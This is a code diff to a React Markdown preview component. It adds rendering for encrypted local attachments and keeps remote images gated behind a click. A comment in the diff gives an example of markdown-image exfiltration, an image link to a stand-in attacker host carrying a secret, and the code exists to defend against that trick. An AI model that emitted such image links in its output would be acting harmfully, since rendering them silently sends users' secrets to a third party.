@@ -1,5 +1,6 @@
-import { useState } from 'react'
-import ReactMarkdown from 'react-markdown'
+import { useEffect, useState } from 'react'
+import ReactMarkdown, { defaultUrlTransform } from 'react-markdown'
+import { attachmentId, resolveAttachment } from '../../lib/attachments.ts'
 import remarkGfm from 'remark-gfm'
 import { MermaidBlock } from './MermaidBlock.tsx'
 
@@ -7,8 +8,28 @@ import { MermaidBlock } from './MermaidBlock.tsx'
 // classic exfil channel: `![x](https://attacker/p?d=SECRET)` fetches the moment
 // it renders. (The engine already refuses to put a secret in a URL, so this is
 // defense-in-depth.) data: images carry no network request, so they're inline.
+// An encrypted capture: decrypted on this computer, never fetched.
+function AttachmentImage({ id, alt }: { id: string; alt?: string }) {
+  const [url, setUrl] = useState<string | null | undefined>(undefined)
+  useEffect(() => {
+    let live = true
+    void resolveAttachment(id).then((u) => live && setUrl(u))
+    return () => {
+      live = false
+    }
+  }, [id])
+  if (url === null) return <span className="text-xs text-faint">🔒 {alt || 'Image'} — can’t be opened (missing or locked)</span>
+  // eslint-disable-next-line jsx-a11y/alt-text
+  return url ? <img src={url} alt={alt ?? ''} className="my-2 max-h-[28rem] max-w-full rounded" /> : null
+}
+
+// Keep xcape-att: links (react-markdown drops unknown protocols by default).
+const keepAttachments = (url: string) => (attachmentId(url) ? url : defaultUrlTransform(url))
+
 function SafeImage({ src, alt }: { src?: string; alt?: string }) {
   const [load, setLoad] = useState(false)
+  const att = attachmentId(src)
+  if (att) return <AttachmentImage id={att} alt={alt} />
   const remote = !!src && /^(https?:)?\/\//i.test(src)
   if (!remote || load) {
     // eslint-disable-next-line jsx-a11y/alt-text
@@ -38,6 +59,7 @@ export function Preview({ content, light = false }: { content: string; light?: b
     <div className="md-preview">
       <ReactMarkdown
         remarkPlugins={[remarkGfm]}
+        urlTransform={keepAttachments}
         // No rehype-raw: raw HTML in the reply is rendered as text, never executed.
         components={{
           img: ({ src, alt }) => <SafeImage src={typeof src === 'string' ? src : undefined} alt={alt} />,
